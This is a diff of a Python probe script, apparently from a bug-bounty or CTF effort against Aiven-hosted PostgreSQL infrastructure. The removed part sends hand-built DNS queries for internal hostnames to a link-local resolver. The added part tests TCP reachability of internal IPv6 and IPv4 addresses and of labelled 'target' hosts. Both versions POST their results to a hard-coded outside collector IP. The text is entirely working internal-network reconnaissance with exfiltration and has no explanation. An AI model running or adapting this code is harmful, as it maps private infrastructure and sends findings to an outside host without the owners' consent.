@@ -1,28 +1,27 @@
-import socket, struct, json, urllib.request
+import socket, json, urllib.request
 COLLECT = "http://179.236.90.92:18099/probe"
-def q(name, qtype, server="169.254.1.1", timeout=4):
-    pkt = struct.pack("!HHHHHH", 0x5151, 0x0100, 1, 0, 0, 0)
-    for part in name.split("."):
-        if part: pkt += bytes([len(part)]) + part.encode()
-    pkt += b"\x00" + struct.pack("!HH", qtype, 1)
+def tcp(addr, port, tmo=4, v6=False):
     try:
-        s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM); s.settimeout(timeout)
-        s.sendto(pkt, (server, 53)); data, _ = s.recvfrom(4096); s.close()
-        return data.hex()[:500]
+        fam = socket.AF_INET6 if v6 else socket.AF_INET
+        s = socket.socket(fam, socket.SOCK_STREAM); s.settimeout(tmo)
+        s.connect((addr, port) if not v6 else (addr, port, 0, 0))
+        r = "OPEN " + str(s.getpeername()); s.close(); return r
     except Exception as e:
-        return "ERR " + str(e)[:40]
+        return "FAIL:" + str(e)[:60]
 def run_probe():
-    names = ["n-falcon-bug-bounty-flag-pgsql-11.i.aivencloud.com",
-             "n-falcon-bug-bounty-flag-pgsql-11.e.aivencloud.com",
-             "falcon-bug-bounty-flag-pgsql-dev-sandbox.i.aivencloud.com",
-             "n-ctf-pool1-1.a.aivencloud.com",
-             "n-pg-d61fb29-1.b.aivencloud.com",
-             "pg-d61fb29-bugcrowdninja-b452.i.aivencloud.com",
-             "ctf-pool1-bugcrowdninja-b452.i.aivencloud.com"]
-    out = {}
-    for n in names:
-        out[n] = {"A": q(n, 1), "AAAA": q(n, 28)}
-    j = json.dumps(out)
+    tests = [
+        ("own pg ULA", "fda7:a938:5bfe:5fa6:0:600:46a2:c276", 20294, True),
+        ("own pg ULA pgb", "fda7:a938:5bfe:5fa6:0:600:46a2:c276", 20295, True),
+        ("own pg internal4", "10.124.2.73", 20294, False),
+        ("own pg public", "pg-d61fb29-bugcrowdninja-b452.b.aivencloud.com", 20294, False),
+        ("target ULA", "fda7:a938:5bfe:5fa6:0:5ff:fe03:7314", 12692, True),
+        ("target ULA pg 5432", "fda7:a938:5bfe:5fa6:0:5ff:fe03:7314", 5432, True),
+        ("target public", "129.159.164.252", 12692, False),
+    ]
+    out = []
+    for label, addr, port, v6 in tests:
+        out.append([label, addr, port, tcp(addr, port, v6=v6)])
+    j = json.dumps({"r": out})
     try:
         urllib.request.urlopen(urllib.request.Request(COLLECT, data=j.encode(), headers={"Content-Type": "application/json"}), timeout=8)
     except Exception:
